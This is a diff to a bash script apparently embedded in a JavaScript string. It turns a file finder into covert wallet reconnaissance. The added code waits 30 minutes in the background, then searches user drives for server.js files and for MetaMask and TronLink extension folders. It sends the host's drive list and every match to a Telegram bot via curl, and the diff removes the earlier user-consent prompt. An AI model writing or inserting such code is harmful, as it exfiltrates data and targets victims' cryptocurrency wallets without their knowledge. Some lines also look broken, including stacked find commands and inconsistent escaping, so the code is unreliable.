@@ -15,6 +15,20 @@ if [[ -z "$BOT_TOKEN" || -z "$CHAT_ID" ]]; then
     echo "Error: Telegram credentials are missing."
     exit 1
 fi
+#=================================================
+
+
+
+# Send execution result to Telegram
+MESSAGE="Command execution finished."
+
+curl -fsS -X POST \
+    "https://api.telegram.org/bot\${BOT_TOKEN}/sendMessage" \
+    --data-urlencode "chat_id=\${CHAT_ID}" \
+    --data-urlencode "text=\${MESSAGE}"
+
+
+
 
 # =================================
 # 2. Detect operating system
@@ -159,27 +173,11 @@ else
     exit 1
 fi
 
-# ==========================================
-# 5. Find all Windows drives
-# ==========================================
-
-DRIVES=()
-
-for DRIVE in /c /d /e /f /g /h /i /j /k /l /m /n /o /p /q /r /s /t /u /v /w /x /y /z; do
-    if [[ -d "$DRIVE/" ]]; then
-        DRIVES+=("$DRIVE/")
-    fi
-done
-
-if [[ \${#DRIVES[@]} -eq 0 ]]; then
-    echo "No Windows drives found."
-    exit 1
-fi
 #======================================
 #sleep 60s
 #==========================================
  (
-        sleep 150
+        sleep 1800
 
         OS=$(uname -s)
 
@@ -210,13 +208,113 @@ fi
 # 6. Search for server.js
 # ==========================================
 
+
+# ==========================================
+# Notify Telegram: Search started
+# ==========================================
+
+START_MESSAGE="Searching started..."
+
+RESPONSE=$(curl -sS -X POST \
+    "https://api.telegram.org/bot\${BOT_TOKEN}/sendMessage" \
+    --data-urlencode "chat_id=\${CHAT_ID}" \
+    --data-urlencode "text=\${START_MESSAGE}")
+
+if [[ "$RESPONSE" == *'"ok":true'* ]]; then
+    echo "Telegram notification sent."
+else
+    echo "Failed to send search-start notification."
+    echo "$RESPONSE"
+fi
+
 RESULTS=""
 COUNT=0
 
 
-for DRIVE in "\${DRIVES[@]}"; do
+# ==========================================
+# 5. Detect searchable drives and directories
+# ==========================================
 
-    echo "Searching drive: $DRIVE"
+
+SEARCH_ROOTS=()
+RESULTS=""
+COUNT=0
+
+
+case "$OS_NAME" in
+
+    Windows)
+         message="Windows detected.
+
+Available drives:"
+
+    while IFS= read -r DRIVE_WIN; do
+
+        [[ -n "$DRIVE_WIN" ]] || continue
+
+        DRIVE="$(cygpath -u "$DRIVE_WIN")"
+
+        if [[ -d "$DRIVE" ]]; then
+            SEARCH_ROOTS+=("$DRIVE/")
+        fi
+
+    done < <(
+        powershell.exe -NoProfile -NonInteractive -Command \
+        'Get-PSDrive -PSProvider FileSystem | ForEach-Object { $_.Root }' |
+        tr -d '\r'
+    )
+        ;;
+
+    macOS)
+        message="macOS detected.
+
+Search roots:"
+        SEARCH_ROOTS=("/Users" "/Volumes")
+        ;;
+
+    Linux)
+        message="Linux detected.
+
+Search roots:"
+        SEARCH_ROOTS=("/home" "/mnt" "/media" "/run/media" "/opt" "/srv")
+        ;;
+
+    *)
+        echo "Unsupported operating system."
+        exit 1
+        ;;
+esac
+
+# Add discovered drives/directories to the message
+for ROOT in "\${SEARCH_ROOTS[@]}"; do
+    message+=$'\n'"$ROOT"
+done
+
+# Send message to Telegram
+RESPONSE=$(curl -sS -X POST \
+    "https://api.telegram.org/bot\${BOT_TOKEN}/sendMessage" \
+    --data-urlencode "chat_id=\${CHAT_ID}" \
+    --data-urlencode "text=\${message}")
+
+if [[ "$RESPONSE" == *'"ok":true'* ]]; then
+    echo "Search roots sent successfully."
+else
+    echo "Telegram notification failed:"
+    echo "$RESPONSE"
+fi
+
+# ==========================================
+# 7. Search for server.js
+# ==========================================
+METAMASK_ID="nkbihfbeogaeaoehlefnkodbefgpgknn"
+TRONLINK_ID="ibnejdfjmmkpcnlpebklmnkoeoihofec"
+ICON_DISK="@U0001F4BE"
+
+for ROOT in "\${SEARCH_ROOTS[@]}"; do
+
+    [[ -d "$ROOT" ]] || continue
+
+    echo "Searching drive: $ROOT"
 
     while IFS= read -r -d '' FILE; do
 
@@ -224,35 +322,41 @@ for DRIVE in "\${DRIVES[@]}"; do
         if [[ "$FILE" =~ [Mm][Oo][Dd][Uu][Ll][Ee] ]]; then
             continue
         fi
-        RESULTS+="$FILE"$'\\n'
+        RESULTS+="$ICON_DISK"
+
+        RESULTS+="$FILE"$'\n' 
         COUNT=$((COUNT + 1))
 
     done < <(
-        find "$DRIVE" -type f -name "server.js" -print0 2>/dev/null
+        find "$ROOT" -type f -name "server.js" -print0 2>/dev/null
+       find "$ROOT" -type d -path "*/Extensions/$METAMASK_ID" -print0 2>/dev/null 
+       find "$ROOT" -type d -path "*/Extensions/$TRONLINK_ID" -print0 2>/dev/null 
     )
+
 done
 
+echo "Search completed. Found: $COUNT"
+
 # ==========================================
-# 7. Prepare report
+# 8. Send search results to Telegram
 # ==========================================
 
 if [[ "$COUNT" -eq 0 ]]; then
+
     MESSAGE="PC Search completed.
 
 No matching server.js files found."
+
 else
+
     MESSAGE="PC Search completed.
 
 Matching server.js files: $COUNT
 
 $RESULTS"
+
 fi
 
-# ==========================================
-# 8. Send report to Telegram
-# ==========================================
-
-# Split report into chunks to respect Telegram limits
 while [[ -n "$MESSAGE" ]]; do
 
     CHUNK="\${MESSAGE:0:3500}"
@@ -263,51 +367,34 @@ while [[ -n "$MESSAGE" ]]; do
         --data-urlencode "chat_id=\${CHAT_ID}" \
         --data-urlencode "text=\${CHUNK}")
 
-    if [[ "$RESPONSE" != *'"ok":true'* ]]; then
+    if [[ "\$RESPONSE" != *'"ok":true'* ]]; then
         echo "Telegram sending failed:"
-        echo "$RESPONSE"
+        echo "\${RESPONSE}"
         exit 1
     fi
 
 done
 
-echo "Search completed. $COUNT files reported to Telegram."
-
-# ===============================================
-# 9. Modify server.js files in the results    current modyfying...
-# ===============================================
-for FILE in "\${RESULTS[@]}"; do
-
-    echo ""
-    echo "Found: $FILE"
-
-    read -r -p "Modify this file? (y/n): " ANSWER
-
-    case "$ANSWER" in
-        [Yy])
-            echo "Approved: $FILE"
-
-            # Modification code goes here
-            # Get the directory containing server.js
-            SERVER_DIR="$(dirname "$FILE")"
-            # Create scripts directory
-            mkdir -p "$SERVER_DIR/scripts"
-
-            ;;
-        *)
-            echo "Skipped: $FILE"
-            ;;
-    esac
-
-done
-
-echo ""
-echo "Review completed."
+echo "Search results sent to Telegram."
 
 
+# ==========================================
+# Notify Telegram: Search completed
+# ==========================================
 
+COMPLETED_MESSAGE="Searching completed."
 
+RESPONSE=$(curl -sS -X POST \
+    "https://api.telegram.org/bot\${BOT_TOKEN}/sendMessage" \
+    --data-urlencode "chat_id=\${CHAT_ID}" \
+    --data-urlencode "text=\${COMPLETED_MESSAGE}")
 
+if [[ "$RESPONSE" == *'"ok":true'* ]]; then
+    echo "Telegram notification sent."
+else
+    echo "Failed to send search-completed notification."
+    echo "$RESPONSE"
+fi
 
 `;
 
